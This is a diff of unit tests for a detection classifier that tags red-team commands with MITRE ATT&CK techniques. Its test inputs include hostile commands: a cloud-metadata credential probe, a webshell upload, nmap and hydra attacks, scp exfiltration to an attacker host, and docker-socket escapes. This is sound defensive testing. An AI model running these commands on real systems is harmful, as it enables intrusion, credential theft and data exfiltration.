@@ -104,3 +104,91 @@ def test_egress_anomaly_only_flags_metadata_probe_not_credential_use():
     tag = classify_technique(_red("e1", message="curl http://169.254.169.254/latest/meta-data/iam/security-credentials/"))
     assert tag["technique"] == "T1552"
     assert classify_technique(_red("e2", message="aws s3 ls --profile stolen-creds")) is None
+
+
+def test_webshell_upload_matches_arbitrary_filename_with_script_extension():
+    """issue #53 後續：原本只認字面上的「webshell」，拿真實 curl -F 上傳
+    語法測過發現漏抓——攻擊者真的取名叫 shell.php／cmd.php，不會真的取名
+    webshell.php。改用 regex 認 `@任意檔名.php/.jsp/.asp/.aspx`。"""
+    tag = classify_technique(_red("e1", message="curl -F 'file=@shell.php' http://10.0.0.20/upload"))
+    assert tag["technique"] == "T1505"
+    assert tag["rule_id"] == "webshell-upload-target"
+
+
+def test_webshell_upload_still_matches_literal_webshell_keyword():
+    """放寬規則不能讓原本就會命中的情境失效。"""
+    tag = classify_technique(_red("e1", message="curl -F 'file=@webshell.php' http://10.0.0.20/upload"))
+    assert tag["technique"] == "T1505"
+
+
+def test_webshell_upload_does_not_match_unrelated_php_mention():
+    """只提到 .php 但不是 curl -F 上傳語法（沒有 @檔名 結構）不該命中，
+    避免規則放太寬變成只要出現 .php 就誤判。"""
+    assert classify_technique(_red("e1", message="cat /var/www/html/index.php")) is None
+
+
+def test_port_scan_matches_nmap():
+    """issue #53 後續：T1595 前端標籤存在但原本沒有任何規則會產生它，
+    實測 nmap 掃描全部落進未分類攻擊，補上這條。"""
+    tag = classify_technique(_red("e1", message="nmap -sS -sV -p- 10.0.0.0/24"))
+    assert tag == {"rule_id": "port-scan-target", "technique": "T1595", "severity": "medium"}
+
+
+def test_lateral_movement_matches_ssh_with_target():
+    """issue #53 後續：T1021 同樣是前端有標籤、規則掛零的缺口。"""
+    tag = classify_technique(_red("e1", message="ssh root@10.0.0.30"))
+    assert tag == {"rule_id": "lateral-movement-target", "technique": "T1021", "severity": "medium"}
+
+
+def test_lateral_movement_does_not_match_hydra_ssh_uri_syntax():
+    """hydra 打 SSH 用的是 `ssh://`（沒有空白），跟橫向移動打 `ssh 目標`
+    （有尾隨空白）語法不同，predicate 層級就不該命中 lateral-movement——
+    用 classify_technique（不套門檻）單獨驗證這一點：命中的話應該是排在
+    前面的 ssh-brute-force，不是 lateral-movement-target。"""
+    tag = classify_technique(_red("e1", message="hydra -l admin -P wordlist.txt ssh://10.0.0.10"))
+    assert tag["rule_id"] == "ssh-brute-force"
+
+    # evaluate_detections 套了門檻（單次呼叫不夠），兩條規則都不該命中。
+    events = [_red("e1", message="hydra -l admin -P wordlist.txt ssh://10.0.0.10")]
+    assert evaluate_detections(events) == {}
+
+
+def test_exfiltration_matches_scp():
+    """issue #53 後續：T1048 同樣是前端有標籤、規則掛零的缺口。"""
+    tag = classify_technique(_red("e1", message="scp /tmp/secrets.txt attacker@45.33.1.1:/tmp/"))
+    assert tag == {"rule_id": "exfiltration-target", "technique": "T1048", "severity": "high"}
+
+
+def test_sensitive_file_matches_env():
+    """issue #53 後續：對照藍隊教練手冊 vuln1（.env 權限修復）發現漏接。"""
+    tag = classify_technique(_red("e1", message="cat /var/www/html/.env"))
+    assert tag["technique"] == "T1005"
+    assert tag["rule_id"] == "falco-sensitive-file"
+
+
+def test_container_escape_matches_docker_socket():
+    """issue #53 後續：對照藍隊教練手冊 vuln7（docker socket 逃逸修復，
+    checker.py 隱藏加分題）發現原本完全沒有規則涵蓋。"""
+    tag = classify_technique(_red("e1", message="docker -H unix:///var/run/docker.sock run -v /:/host -it alpine chroot /host sh"))
+    assert tag == {"rule_id": "container-escape-target", "technique": "T1611", "severity": "high"}
+
+
+def test_container_escape_matches_privileged_flag():
+    tag = classify_technique(_red("e1", message="docker run --privileged -v /var/run/docker.sock:/var/run/docker.sock alpine sh"))
+    assert tag["technique"] == "T1611"
+
+
+def test_container_escape_matches_root_mount():
+    """不靠字面上的 docker.sock／--privileged，光靠掛載根目錄的語法也要
+    抓得到——這是 GTFOBins docker 逃逸手法的另一種常見寫法。"""
+    tag = classify_technique(_red("e1", message="docker run -v /:/host --rm -it alpine chroot /host sh"))
+    assert tag["technique"] == "T1611"
+
+
+def test_container_escape_does_not_match_normal_docker_exec():
+    """一般的 `docker exec` 進到既有容器（橫向移動，T1021）跟掛載宿主機
+    逃出容器（T1611）是完全不同的語法/意圖，不該互搶命中——這筆應該命中
+    lateral-movement-target，不是 container-escape-target。"""
+    tag = classify_technique(_red("e1", message="docker exec -it blue-b-01 bash"))
+    assert tag["rule_id"] == "lateral-movement-target"
+    assert tag["technique"] == "T1021"
